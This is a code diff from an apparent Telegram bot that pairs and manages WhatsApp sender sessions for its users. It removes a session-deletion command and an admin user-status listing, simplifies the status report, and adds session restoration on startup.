-  const us = userSessions.get(uid);
-  if (us && us.sock) {
-    return ctx.reply(`✅ ☇ Aapka sender connected hai\nNumber: ${phone || "-"}\nStatus: Online`);
-  }
-  return ctx.reply("🪧 ☇ Aapka koi sender connect nahi. /pair 62××× use karein");
-});
-
-bot.command("delsender", async (ctx) => {
-  const uid = String(ctx.from.id);
-  const phone = userPhoneMap.get(uid);
-  if (!phone) return ctx.reply("🪧 ☇ Aapka koi sender session nahi mila");
-  try {
-    const dir = createSessionDir(phone);
-    clearUserSession(uid);
-    if (fs.existsSync(dir)) fs.rmSync(dir, { recursive: true, force: true });
-    return ctx.reply("✅ ☇ Aapka sender session delete ho gaya. Dobara /pair se connect karein");
-  } catch (e) {
-    return ctx.reply("❌ ☇ Session delete fail");
+    console.error("Error /addsender:", err);
+    return ctx.reply("❌ ☇ Pairing code lene mein nakami, chand seconds baad try karein.");
   }
 });
 
 startSesi();
+restoreUserSessions().catch(e => console.log('restore err', e));
 
 bot.command("resetsession", checkOwner, async (ctx) => {
   const isOwner = Array.isArray(OWNER_IDS)
@@ -8267,87 +7475,15 @@ bot.command("resetsession", checkOwner, async (ctx) => {
 });
 
 // ====================== STATUS ======================
-
-// ====================== ALL BOT USERS STATUS ======================
-bot.command(["usersstatus", "allusers", "userlist"], checkAdmin, async (ctx) => {
-  try {
-    let prem = [];
-    try {
-      const p = JSON.parse(fs.readFileSync("./database/premium.json", "utf8"));
-      if (Array.isArray(p)) prem = p.map(String);
-      else if (p && typeof p === "object") prem = Object.keys(p);
-    } catch (e) {}
-
-    const admins = (adminUsers || []).map(String);
-    const owners = (OWNER_IDS || []).map(String);
-
-    const lines = [];
-    lines.push("┏━━ ALL BOT USERS STATUS ━━");
-
-    // connected senders
-    lines.push("┃");
-    lines.push("┃ ▸ CONNECTED SENDERS");
-    if (userPhoneMap.size === 0) {
-      lines.push("┃   (koi sender pair nahi)");
-    } else {
-      for (const [uid, phone] of userPhoneMap.entries()) {
-        const us = userSessions.get(String(uid));
-        const live = us && us.sock && us.sock.user ? "ONLINE" : "OFFLINE";
-        const role = owners.includes(String(uid)) ? "OWNER" : admins.includes(String(uid)) ? "ADMIN" : prem.includes(String(uid)) ? "PREM" : "USER";
-        lines.push(`┃   ${uid} | ${phone} | ${live} | ${role}`);
-      }
-    }
-
-    lines.push("┃");
-    lines.push("┃ ▸ PREMIUM");
-    if (!prem.length) lines.push("┃   (empty)");
-    else prem.slice(0, 40).forEach((id) => lines.push(`┃   ${id}`));
-
-    lines.push("┃");
-    lines.push("┃ ▸ ADMINS");
-    if (!admins.length) lines.push("┃   (empty)");
-    else admins.forEach((id) => lines.push(`┃   ${id}`));
-
-    lines.push("┃");
-    lines.push("┃ ▸ OWNERS");
-    owners.forEach((id) => lines.push(`┃   ${id}`));
-
-    lines.push("┃");
-    lines.push(`┃ Total paired: ${userPhoneMap.size}`);
-    lines.push(`┃ Premium: ${prem.length} | Admin: ${admins.length}`);
-    lines.push("┗━━━━━━━━━━━━━━━━━━━━━━");
-
-    const msg = "<pre>" + lines.join("\n") + "</pre>";
-    // telegram 4096 limit
-    if (msg.length > 4000) {
-      await ctx.reply(msg.slice(0, 4000), { parse_mode: "HTML" });
-      await ctx.reply("<pre>" + msg.slice(4000) + "</pre>", { parse_mode: "HTML" });
-    } else {
-      await ctx.reply(msg, { parse_mode: "HTML" });
-    }
-  } catch (e) {
-    console.error("usersstatus err:", e);
-    ctx.reply("❌ users status nahi dikh saka");
-  }
-});
-
-// Upgrade status command - show multi sender summary too
 bot.command("status", checkOwner, checkAdmin, async (ctx) => {
   try {
     const waStatus = sock && sock.user ? "✅ Connected" : "❌ Disconnected";
-    let pairedLive = 0;
-    for (const [uid, us] of userSessions.entries()) {
-      if (us && us.sock && us.sock.user) pairedLive++;
-    }
     const message = `
 <blockquote>
 ┏━━━━━━━━━━━━━━━━━━━━
 ┃ STATUS WHATSAPP
 ┣━━━━━━━━━━━━━━━━━━━━
-┃ ⌬ GLOBAL SOCK : ${waStatus}
-┃ ⌬ PAIRED USERS : ${userPhoneMap.size}
-┃ ⌬ LIVE SENDERS : ${pairedLive}
-┃ ⌬ /usersstatus for full list
+┃ ⌬ STATUS : ${waStatus}
 ┗━━━━━━━━━━━━━━━━━━━━
 </blockquote>
 `;
